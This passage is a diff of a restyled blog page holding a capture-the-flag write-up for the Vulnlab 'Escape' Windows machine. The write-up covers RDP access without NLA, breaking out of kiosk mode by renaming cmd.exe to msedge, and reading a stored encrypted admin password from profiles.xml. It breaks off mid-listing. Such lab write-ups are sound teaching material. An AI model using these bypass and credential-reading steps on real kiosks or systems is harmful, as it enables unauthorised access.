@@ -1,12 +1,12 @@
 <!DOCTYPE html>
-<html lang="en" data-appearance="auto" data-view="list">
+<html lang="en" data-appearance="auto">
 
 <head>
   <meta charset="utf-8">
   <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
   <title>Escape - Vulnlab · serioton</title>
   <meta name="color-scheme" content="light dark">
-  <meta name="theme-color" content="#f4f6fa">
+  <meta name="theme-color" content="#fafafa">
   <link rel="canonical" href="https://seriotonctf.github.io/Escape-Vulnlab/">
   <meta name="google-site-verification" content="LRXlb96eJZdorgjhDUO6FwmpjXL9noPqs730qA_anbg">
   
@@ -39,27 +39,22 @@
     (function () {
       var d = document.documentElement, s = null;
       d.classList.add('js');
-      try { s = localStorage.getItem('morpho-appearance'); } catch (e) {}
+      try { s = localStorage.getItem('sumi-appearance') || localStorage.getItem('morpho-appearance'); } catch (e) {}
       var a = s || d.getAttribute('data-appearance');
       var dark = a === 'dark' || (a === 'auto' && matchMedia('(prefers-color-scheme: dark)').matches);
-      var v = null;
-      
       d.setAttribute('data-appearance', a);
       d.setAttribute('data-theme', dark ? 'dark' : 'light');
-      if (dark) document.querySelector('meta[name="theme-color"]').content = '#0a0e18';
-      
+      if (dark) document.querySelector('meta[name="theme-color"]').content = '#151617';
     })();
   </script>
-  <link rel="preload" as="font" type="font/woff2" crossorigin href="/fonts/bricolage-grotesque-latin.woff2">
   <link rel="preload" as="font" type="font/woff2" crossorigin href="/fonts/ibm-plex-sans-latin.woff2">
+  <link rel="preload" as="font" type="font/woff2" crossorigin href="/fonts/jetbrains-mono-latin.woff2">
   
-<link rel="stylesheet" href="/css/morpho.css">
+<link rel="stylesheet" href="/css/sumi.css">
 
   <style>
-    :root { --accent: #2547d0; }
-    [data-theme="dark"] { --accent: #7d95ff; }
     
-    :root { --font-prose: "IBM Plex Sans", ui-sans-serif, system-ui, -apple-system, "Segoe UI", sans-serif; }
+    
     @view-transition { navigation: auto; }
   </style>
   <link rel="apple-touch-icon" href="/img/cat-icon-touch.png">
@@ -68,45 +63,25 @@
 
 
 
+  <script type="speculationrules">{"prefetch":[{"where":{"and":[{"href_matches":"/*"},{"not":{"href_matches":"/*.*"}}]},"eagerness":"moderate"}]}</script>
 <meta name="generator" content="Hexo 6.3.0"><script defer src="https://cloud.umami.is/script.js" data-website-id="d3055fdb-ca5d-4cda-9e97-594c34c16316" data-domains="seriotonctf.github.io"></script></head>
 
-<body class="is-post body-plex">
+<body class="is-post">
   <a class="skip-link" href="#main">Skip to content</a>
   <header class="site-header" data-header>
-  <div class="header-inner">
+  <div class="wrap header-inner">
     <a class="brand" href="/" aria-label="serioton">
       
-<svg class="wing-mark" viewBox="0 0 32 32" width="28" height="28" aria-hidden="true">
-  <defs>
-    <linearGradient id="wing-sheen-h" x1="0" y1="0" x2="1" y2="1">
-      <stop offset="0" stop-color="var(--sheen-a)"/>
-      <stop offset=".55" stop-color="var(--sheen-b)"/>
-      <stop offset="1" stop-color="var(--sheen-c)"/>
-    </linearGradient>
-  </defs>
-  <g fill="url(#wing-sheen-h)">
-    <path d="M15.2 14.6C12.4 6.8 6.4 2.9 3.4 4.6 0.6 6.2 2.2 12.6 8.6 14.9c2.1.8 4.3 1 6.6.9z"/>
-    <path d="M16.8 14.6c2.8-7.8 8.8-11.7 11.8-10 2.8 1.6 1.2 8-5.2 10.3-2.1.8-4.3 1-6.6.9z"/>
-    <path d="M15.2 17.2c-4.6-.4-8.6 1.2-9.6 4.4-.9 3 1.4 5.6 4.3 4.6 2.8-1 4.6-4.6 5.3-9z"/>
-    <path d="M16.8 17.2c4.6-.4 8.6 1.2 9.6 4.4.9 3-1.4 5.6-4.3 4.6-2.8-1-4.6-4.6-5.3-9z"/>
-  </g>
-  <rect x="15.35" y="10.5" width="1.3" height="15" rx=".65" fill="var(--ink)"/>
-</svg>
-
       <span class="brand-name">serioton</span>
     </a>
     <nav class="site-nav" aria-label="Primary" data-nav>
       <ul>
         
-          <li><a href="/">Home</a></li>
+          <li><a href="/">Posts</a></li>
         
           <li><a href="/categories/cheatsheet/">Cheatsheets</a></li>
         
-          <li><a href="/archives/">Archives</a></li>
-        
           <li><a href="/tags/">Tags</a></li>
-        
-          <li><a href="/categories/">Categories</a></li>
         
           <li><a href="/about/">About</a></li>
         
@@ -114,10 +89,8 @@
     </nav>
     <div class="header-actions">
       
-      <button class="search-trigger" type="button" data-search-open>
+      <button class="icon-btn" type="button" data-search-open aria-keyshortcuts="/" aria-label="Search" title="Search ( / )">
         <svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="m21 21-4.34-4.34" /><circle cx="11" cy="11" r="8" /></svg>
-        <span class="search-trigger-label">Search</span>
-        <kbd class="search-trigger-kbd" data-mod-key aria-hidden="true">Ctrl K</kbd>
       </button>
       
       <button class="icon-btn appearance-btn" type="button" data-appearance-toggle
@@ -132,202 +105,301 @@
       </button>
     </div>
   </div>
-  <div class="read-progress" data-progress aria-hidden="true"></div>
 </header>
 
   <main id="main" class="main" tabindex="-1">
     
-    
-<article class="post" style="--h: 174">
+<article class="wrap post has-toc">
   <header class="post-head">
-    <div class="post-wash" aria-hidden="true"></div>
-    <div class="wrap post-head-inner">
-      
-        <nav class="crumbs" aria-label="Category">
-          <a style="--cat-l:#2f5bd3;--cat-d:#8aa8ff" href="/categories/writeups/">writeups</a>
-        </nav>
-      
-      <h1 class="post-title">Escape - Vulnlab</h1>
-      
-      
+    <h1>Escape - Vulnlab</h1>
+    
 <ul class="post-meta">
+  <li><a href="/categories/writeups/">Writeups</a></li>
   <li><time datetime="2024-05-28T18:57:00.000Z">May 28, 2024</time></li>
-  <li class="meta-updated">Updated <time datetime="2026-05-24T17:16:29.000Z">May 24, 2026</time></li>
+  <li>Updated <time datetime="2026-05-24T17:16:29.000Z">May 24, 2026</time></li>
   <li>2 min read</li>
-  <li class="meta-words">521 words</li>
 </ul>
 
-      
-    </div>
+    
+    
   </header>
 
-  <div class="wrap post-grid">
-    <div class="post-main">
-      <div class="prose" data-prose
-           data-copy="Copy" data-copied="Copied"
-           data-expand="Show all {n} lines" data-collapse="Collapse"
-           data-fold="30"
-           data-code-copy="1"
-           data-lightbox="1">
-        <p>Escape is an easy Windows machine created by xct and kozie. It involves Kiosk escape, capturing a password from an encrypted RDP profile, and bypassing UAC.</p>
-<h2 id="NMAP"><a href="#NMAP" class="headerlink" title="NMAP"></a>NMAP</h2><figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">PORT     STATE SERVICE</span><br><span class="line">3389/tcp open  ms-wbt-server</span><br></pre></td></tr></table></div></figure>
+  <div class="post-main">
+    <div class="prose" data-prose
+         data-copied="Copied" data-collapse="Collapse"
+         data-lightbox="1">
+      <p>Escape is an easy Windows machine created by xct and kozie. It involves Kiosk escape, capturing a password from an encrypted RDP profile, and bypassing UAC.</p>
+<h2 id="NMAP"><a href="#NMAP" class="headerlink" title="NMAP"></a>NMAP</h2><figure class="highlight plaintext"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre>PORT     STATE SERVICE
+3389/tcp open  ms-wbt-server</pre></div></figure>
 <p>From the NMAP scan, we see just one port open, which is RDP.</p>
 <h2 id="RDP"><a href="#RDP" class="headerlink" title="RDP"></a>RDP</h2><p>We don’t have any credentials, but we can try to RDP without providing anything and by disabling nla protocol security:</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>xfreerdp /v:10.10.103.87 /size:1280x720 /tls-seclevel:0 -sec-nla</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>xfreerdp /v:10.10.103.87 /size:1280x720 /tls-seclevel:0 -sec-nla</span></pre></div></figure>
 <p>We are presented with a conference display screen and a message saying we can login as <code class="nb">KioskUser0</code> without a password:<br><img loading="lazy" decoding="async" src="https://serioton.notion.site/image/https%3A%2F%2Fprod-files-secure.s3.us-west-2.amazonaws.com%2F9163bddd-7f46-4e82-a292-895fe15866d3%2Fc2290dc0-4715-407b-9c61-db9d210e213c%2FPasted_image_20240528184035.png?table=block&id=bfd066a2-fcf0-4fd3-a07c-97babe8bcff2&spaceId=9163bddd-7f46-4e82-a292-895fe15866d3&width=2000&userId=&cache=v2" alt="Pasted image 20240528184035.png"><br>Indeed, we got in and find ourselves inside a kiosk mode, a feature used to limit what a user can do on a machine.<br><img loading="lazy" decoding="async" src="https://serioton.notion.site/image/https%3A%2F%2Fprod-files-secure.s3.us-west-2.amazonaws.com%2F9163bddd-7f46-4e82-a292-895fe15866d3%2F63419e3a-78eb-483a-b60c-ea6f2f33fc5f%2FUntitled.png?table=block&id=b317a29e-62c6-486d-9c06-d777149a1fbe&spaceId=9163bddd-7f46-4e82-a292-895fe15866d3&width=2000&userId=&cache=v2" alt="Untitled"></p>
 <h2 id="Kiosk-Escape"><a href="#Kiosk-Escape" class="headerlink" title="Kiosk Escape"></a>Kiosk Escape</h2><p>So our goal is to escape this mode and get full access to the machine. If we search for kiosk mode escape, we can find <a target="_blank" rel="noopener" href="https://blog.nviso.eu/2022/05/24/breaking-out-of-windows-kiosks-using-only-microsoft-edge/">this article</a> that talks about it.<br>An easy way to escape is to press the Windows key, search for msedge and start it, then from the search bar we can type <code class="nb">file:///C:/</code> and go into the C drive<br><img loading="lazy" decoding="async" src="https://serioton.notion.site/image/https%3A%2F%2Fprod-files-secure.s3.us-west-2.amazonaws.com%2F9163bddd-7f46-4e82-a292-895fe15866d3%2F08131e4b-807b-4ec5-912f-900a465c301d%2FPasted_image_20240528190215.png?table=block&id=64619fa4-4951-4b47-a572-095be0a72bb4&spaceId=9163bddd-7f46-4e82-a292-895fe15866d3&width=1290&userId=&cache=v2" alt="Pasted image 20240528190215.png"><br>Now, we can navigate to <code>C:/Windows/System32/</code>, click on <code class="nb">cmd.exe</code>, and it will download.<br><img loading="lazy" decoding="async" src="https://serioton.notion.site/image/https%3A%2F%2Fprod-files-secure.s3.us-west-2.amazonaws.com%2F9163bddd-7f46-4e82-a292-895fe15866d3%2Fbeddbadd-f244-46e9-9e4f-7305e9db014f%2FPasted_image_20240528190408.png?table=block&id=4feec7f8-04e1-410e-b421-7e00c34df9ca&spaceId=9163bddd-7f46-4e82-a292-895fe15866d3&width=1800&userId=&cache=v2" alt="Pasted image 20240528190408.png"><br>After that, we can open the Downloads folder and find it there. However, if we try to open it, the following message appears: <code>This operation has been canceled due to system limitations. Contact your system administrator.</code><br><img loading="lazy" decoding="async" src="https://serioton.notion.site/image/https%3A%2F%2Fprod-files-secure.s3.us-west-2.amazonaws.com%2F9163bddd-7f46-4e82-a292-895fe15866d3%2Ff97a8bb1-131e-4124-8c3f-d0b7a8d0ed7e%2FPasted_image_20240528190922.png?table=block&id=4ea1cd2b-a7aa-4d24-93b6-fd7abad1c305&spaceId=9163bddd-7f46-4e82-a292-895fe15866d3&width=1560&userId=&cache=v2" alt="Pasted image 20240528190922.png"><br>This restriction is due to Kiosk mode, which only allows Microsoft edge. So, what if we rename <code class="nb">cmd.exe</code> to <code class="nb">msedge</code><br><img loading="lazy" decoding="async" src="https://serioton.notion.site/image/https%3A%2F%2Fprod-files-secure.s3.us-west-2.amazonaws.com%2F9163bddd-7f46-4e82-a292-895fe15866d3%2F237dd2a6-2258-45b3-9a58-d2326bd0297c%2FUntitled.png?table=block&id=21e9ebe8-e4b3-42b7-b9d6-a26884a01d25&spaceId=9163bddd-7f46-4e82-a292-895fe15866d3&width=2000&userId=&cache=v2" alt="Untitled"><br>You guessed it right! it will launch <code class="nb">cmd.exe</code>. That’s because AppLocker is only checking the file name instead of the path.</p>
 <h2 id="User"><a href="#User" class="headerlink" title="User"></a>User</h2><p>Now that we’ve escaped the Kiosk mode and have command prompt running, we can grab our user flag.</p>
-<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">C:\Users\kioskUser0\Desktop&gt;dir</span><br><span class="line">The system cannot find message text for message number 0x235e in the message file for Application.</span><br><span class="line">The system cannot find message text for message number 0x235b in the message file for Application.</span><br><span class="line"></span><br><span class="line">DNS bad key.</span><br><span class="line">02/04/2024  02:15 AM    The system cannot find message text for message number 0x2373 in the message file for Application.</span><br><span class="line">                                       .</span><br><span class="line">02/04/2024  02:15 AM    The system cannot find message text for message number 0x2373 in the message file for Application.</span><br><span class="line">                                       ..</span><br><span class="line">02/03/2024  04:47 AM             2,352 Microsoft Edge.lnk</span><br><span class="line">02/03/2024  04:48 AM                36 user_07eb46.txt</span><br><span class="line">      The system cannot find message text for message number 0x2378 in the message file for Application.</span><br><span class="line">      The system cannot find message text for message number 0x2379 in the message file for Application.</span><br><span class="line"></span><br><span class="line">C:\Users\kioskUser0\Desktop&gt;type user_07eb46.txt</span><br><span class="line">VL&#123;REDCATED&#125;</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre>C:\Users\kioskUser0\Desktop&gt;dir
+The system cannot find message text for message number 0x235e in the message file for Application.
+The system cannot find message text for message number 0x235b in the message file for Application.
+
+DNS bad key.
+02/04/2024  02:15 AM    The system cannot find message text for message number 0x2373 in the message file for Application.
+                                       .
+02/04/2024  02:15 AM    The system cannot find message text for message number 0x2373 in the message file for Application.
+                                       ..
+02/03/2024  04:47 AM             2,352 Microsoft Edge.lnk
+02/03/2024  04:48 AM                36 user_07eb46.txt
+      The system cannot find message text for message number 0x2378 in the message file for Application.
+      The system cannot find message text for message number 0x2379 in the message file for Application.
+
+C:\Users\kioskUser0\Desktop&gt;type user_07eb46.txt
+VL&#123;REDCATED&#125;</pre></div></figure>
 <p>As you can see, the command prompt is throwing errors. To get rid of that, we can spawn PowerShell, and all those errors would disappear.</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-out">C:\Users\kioskUser0\Desktop&gt;powershell</span><br><span class="line is-out">Windows PowerShell</span><br><span class="line is-out">Copyright (C) Microsoft Corporation. All rights reserved.</span><br><span class="line is-out"></span><br><span class="line is-out">Try the new cross-platform PowerShell &lt;https://aka.ms/pscore6&gt;</span><br><span class="line is-out"></span><br><span class="line is-cmd"><span class="m-prompt">PS C:\Users\kioskUser0\Desktop&gt; </span>ls</span><br><span class="line is-out"></span><br><span class="line is-out">    Directory: C:\Users\kioskUser0\Desktop</span><br><span class="line is-out"></span><br><span class="line is-out">Mode                 LastWriteTime         Length Name</span><br><span class="line is-out">----                 -------------         ------ ----</span><br><span class="line is-out">-a----          2/3/2024   3:47 AM           2352 Microsoft Edge.lnk</span><br><span class="line is-out">-a----          2/3/2024   3:48 AM             36 user_07eb46.txt</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre>C:\Users\kioskUser0\Desktop&gt;powershell
+Windows PowerShell
+Copyright (C) Microsoft Corporation. All rights reserved.
+
+Try the new cross-platform PowerShell &lt;https://aka.ms/pscore6&gt;
+
+<span class="is-cmd"><span class="m-prompt">PS C:\Users\kioskUser0\Desktop&gt; </span>ls</span>
+
+    Directory: C:\Users\kioskUser0\Desktop
+
+Mode                 LastWriteTime         Length Name
+----                 -------------         ------ ----
+-a----          2/3/2024   3:47 AM           2352 Microsoft Edge.lnk
+-a----          2/3/2024   3:48 AM             36 user_07eb46.txt</pre></div></figure>
 <h2 id="PrivEsc"><a href="#PrivEsc" class="headerlink" title="PrivEsc"></a>PrivEsc</h2><p>In <code class="nb">C:\</code>, we can see a folder called <code class="nb">_admin</code> :</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">PS C:\&gt; </span>cmd /c dir /A</span><br><span class="line is-out"> Volume in drive C has no label.</span><br><span class="line is-out"> Volume Serial Number is 4A4B-52B4</span><br><span class="line is-out"></span><br><span class="line is-out"> Directory of C:\</span><br><span class="line is-out"></span><br><span class="line is-out">02/04/2024  01:52 AM    &lt;DIR&gt;          $Recycle.Bin</span><br><span class="line is-out">02/03/2024  10:36 AM    &lt;DIR&gt;          $WinREAgent</span><br><span class="line is-out">02/03/2024  12:32 PM    &lt;JUNCTION&gt;     Documents and Settings [C:\Users]</span><br><span class="line is-out">02/04/2024  02:35 AM             8,192 DumpStack.log</span><br><span class="line is-out">05/28/2024  10:32 AM             8,192 DumpStack.log.tmp</span><br><span class="line is-out">05/28/2024  10:32 AM       418,598,912 hiberfil.sys</span><br><span class="line is-out">02/03/2024  04:11 AM    &lt;DIR&gt;          inetpub</span><br><span class="line is-out">05/28/2024  10:32 AM     1,207,959,552 pagefile.sys</span><br><span class="line is-out">12/07/2019  02:14 AM    &lt;DIR&gt;          PerfLogs</span><br><span class="line is-out">02/03/2024  07:03 AM    &lt;DIR&gt;          Program Files</span><br><span class="line is-out">02/03/2024  04:03 AM    &lt;DIR&gt;          Program Files (x86)</span><br><span class="line is-out">02/04/2024  02:02 AM    &lt;DIR&gt;          ProgramData</span><br><span class="line is-out">05/28/2024  10:33 AM    &lt;DIR&gt;          Recovery</span><br><span class="line is-out">05/28/2024  10:32 AM        16,777,216 swapfile.sys</span><br><span class="line is-out">02/03/2024  03:32 AM    &lt;DIR&gt;          System Volume Information</span><br><span class="line is-out">02/03/2024  04:43 AM    &lt;DIR&gt;          Users</span><br><span class="line is-out">05/28/2024  10:35 AM    &lt;DIR&gt;          Windows</span><br><span class="line is-out">02/03/2024  04:05 AM    &lt;DIR&gt;          _admin</span><br><span class="line is-out">               5 File(s)  1,643,352,064 bytes</span><br><span class="line is-out">              13 Dir(s)   6,637,834,240 bytes free</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">PS C:\&gt; </span>cmd /c dir /A</span>
+ Volume in drive C has no label.
+ Volume Serial Number is 4A4B-52B4
+
+ Directory of C:\
+
+02/04/2024  01:52 AM    &lt;DIR&gt;          $Recycle.Bin
+02/03/2024  10:36 AM    &lt;DIR&gt;          $WinREAgent
+02/03/2024  12:32 PM    &lt;JUNCTION&gt;     Documents and Settings [C:\Users]
+02/04/2024  02:35 AM             8,192 DumpStack.log
+05/28/2024  10:32 AM             8,192 DumpStack.log.tmp
+05/28/2024  10:32 AM       418,598,912 hiberfil.sys
+02/03/2024  04:11 AM    &lt;DIR&gt;          inetpub
+05/28/2024  10:32 AM     1,207,959,552 pagefile.sys
+12/07/2019  02:14 AM    &lt;DIR&gt;          PerfLogs
+02/03/2024  07:03 AM    &lt;DIR&gt;          Program Files
+02/03/2024  04:03 AM    &lt;DIR&gt;          Program Files (x86)
+02/04/2024  02:02 AM    &lt;DIR&gt;          ProgramData
+05/28/2024  10:33 AM    &lt;DIR&gt;          Recovery
+05/28/2024  10:32 AM        16,777,216 swapfile.sys
+02/03/2024  03:32 AM    &lt;DIR&gt;          System Volume Information
+02/03/2024  04:43 AM    &lt;DIR&gt;          Users
+05/28/2024  10:35 AM    &lt;DIR&gt;          Windows
+02/03/2024  04:05 AM    &lt;DIR&gt;          _admin
+               5 File(s)  1,643,352,064 bytes
+              13 Dir(s)   6,637,834,240 bytes free</pre></div></figure>
 <p>Inside it, we find a file called <code class="nb">profile.xml</code> related to <code>Remote Desktop Plus</code>.</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">PS C:\&gt; </span>cd .\_admin\</span><br><span class="line is-cmd"><span class="m-prompt">PS C:\_admin&gt; </span>ls</span><br><span class="line is-out"></span><br><span class="line is-out">    Directory: C:\_admin</span><br><span class="line is-out"></span><br><span class="line is-out">Mode                 LastWriteTime         Length Name</span><br><span class="line is-out">----                 -------------         ------ ----</span><br><span class="line is-out">d-----          2/3/2024   3:04 AM                installers</span><br><span class="line is-out">d-----          2/3/2024   3:05 AM                passwords</span><br><span class="line is-out">d-----          2/3/2024   3:05 AM                temp</span><br><span class="line is-out">-a----          2/3/2024   3:03 AM              0 Default.rdp</span><br><span class="line is-out">-a----          2/3/2024   3:04 AM            574 profiles.xml</span><br><span class="line is-out"></span><br><span class="line is-cmd"><span class="m-prompt">PS C:\_admin&gt; </span>cat .\profiles.xml</span><br><span class="line is-out">&lt;?xml version=&quot;1.0&quot; encoding=&quot;utf-16&quot;?&gt;</span><br><span class="line is-out">&lt;!-- Remote Desktop Plus --&gt;</span><br><span class="line is-out">&lt;Data&gt;</span><br><span class="line is-out">  &lt;Profile&gt;</span><br><span class="line is-out">    &lt;ProfileName&gt;admin&lt;/ProfileName&gt;</span><br><span class="line is-out">    &lt;UserName&gt;127.0.0.1&lt;/UserName&gt;</span><br><span class="line is-out">    &lt;Password&gt;JWqkl6IDfQxXXmiHIKIP8ca0G9XxnWQZgvtPgON2vWc=&lt;/Password&gt;</span><br><span class="line is-out">    &lt;Secure&gt;False&lt;/Secure&gt;</span><br><span class="line is-out">  &lt;/Profile&gt;</span><br><span class="line is-out">&lt;/Data&gt;</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">PS C:\&gt; </span>cd .\_admin\</span>
+<span class="is-cmd"><span class="m-prompt">PS C:\_admin&gt; </span>ls</span>
+
+    Directory: C:\_admin
+
+Mode                 LastWriteTime         Length Name
+----                 -------------         ------ ----
+d-----          2/3/2024   3:04 AM                installers
+d-----          2/3/2024   3:05 AM                passwords
+d-----          2/3/2024   3:05 AM                temp
+-a----          2/3/2024   3:03 AM              0 Default.rdp
+-a----          2/3/2024   3:04 AM            574 profiles.xml
+
+<span class="is-cmd"><span class="m-prompt">PS C:\_admin&gt; </span>cat .\profiles.xml</span>
+&lt;?xml version=&quot;1.0&quot; encoding=&quot;utf-16&quot;?&gt;
+&lt;!-- Remote Desktop Plus --&gt;
+&lt;Data&gt;
+  &lt;Profile&gt;
+    &lt;ProfileName&gt;admin&lt;/ProfileName&gt;
+    &lt;UserName&gt;127.0.0.1&lt;/UserName&gt;
+    &lt;Password&gt;JWqkl6IDfQxXXmiHIKIP8ca0G9XxnWQZgvtPgON2vWc=&lt;/Password&gt;
+    &lt;Secure&gt;False&lt;/Secure&gt;
+  &lt;/Profile&gt;
+&lt;/Data&gt;</pre></div></figure>
 <p>We can find the actual Remote Desktop Plus program inside <code>C:\Program Files (x86)\Remote Desktop Plus</code>.</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">PS C:\&gt; </span>cd &#x27;.\Program Files (x86)\&#x27;</span><br><span class="line is-cmd"><span class="m-prompt">PS C:\Program Files (x86)&gt; </span>ls</span><br><span class="line is-out"></span><br><span class="line is-out">    Directory: C:\Program Files (x86)</span><br><span class="line is-out"></span><br><span class="line is-out">Mode                 LastWriteTime         Length Name</span><br><span class="line is-out">----                 -------------         ------ ----</span><br><span class="line is-out">d-----         12/7/2019   1:31 AM                Common Files</span><br><span class="line is-out">d-----          2/3/2024   3:07 AM                Internet Explorer</span><br><span class="line is-out">d-----          2/3/2024   3:14 AM                Microsoft</span><br><span class="line is-out">d-----         12/7/2019   1:31 AM                Microsoft.NET</span><br><span class="line is-out">d-----          2/3/2024   3:03 AM                Remote Desktop Plus</span><br><span class="line is-out">d-----          2/3/2024   3:07 AM                Windows Defender</span><br><span class="line is-out">d-----          2/3/2024   3:07 AM                Windows Mail</span><br><span class="line is-out">d-----          2/3/2024   3:07 AM                Windows Media Player</span><br><span class="line is-out">d-----         12/7/2019   1:54 AM                Windows Multimedia Platform</span><br><span class="line is-out">d-----         12/7/2019   1:50 AM                Windows NT</span><br><span class="line is-out">d-----          2/3/2024   3:07 AM                Windows Photo 